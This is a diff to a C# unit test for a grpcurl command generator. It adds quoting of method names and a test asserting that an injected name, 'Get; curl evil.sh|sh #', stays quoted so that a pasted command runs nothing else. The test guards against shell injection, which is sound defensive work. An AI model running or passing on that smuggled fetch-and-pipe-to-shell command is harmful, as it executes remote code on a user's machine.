@@ -57,8 +57,10 @@ public sealed class GrpcToolingTests : IDisposable
     public void CodeGen_Grpcurl()
     {
         var plain = Grpcurl.Generate(new Uri("http://localhost:5001"), [new("x-user", "a'b")], "{ \"id\": 1 }", "shop.Catalog", "GetItem", ["protos/shop/catalog.proto"], ["protos"]);
-        Assert.Equal("grpcurl -plaintext -import-path 'protos' -proto 'protos/shop/catalog.proto' -H 'x-user: a'\\''b' -d '{\"id\":1}' localhost:5001 shop.Catalog/GetItem", plain);
+        Assert.Equal("grpcurl -plaintext -import-path 'protos' -proto 'protos/shop/catalog.proto' -H 'x-user: a'\\''b' -d '{\"id\":1}' localhost:5001 'shop.Catalog/GetItem'", plain);
         var tls = Grpcurl.Generate(new Uri("https://api.example"), [], "", "shop.Catalog", "ListItems", [], []);
-        Assert.Equal("grpcurl -d '{}' api.example:443 shop.Catalog/ListItems", tls);
+        Assert.Equal("grpcurl -d '{}' api.example:443 'shop.Catalog/ListItems'", tls);
+        // Names from a request file are data: quoted, so a pasted command runs nothing else.
+        Assert.EndsWith("'shop.Catalog/Get; curl evil.sh|sh #'", Grpcurl.Generate(new Uri("http://h:1"), [], "", "shop.Catalog", "Get; curl evil.sh|sh #", [], []));
     }
 }
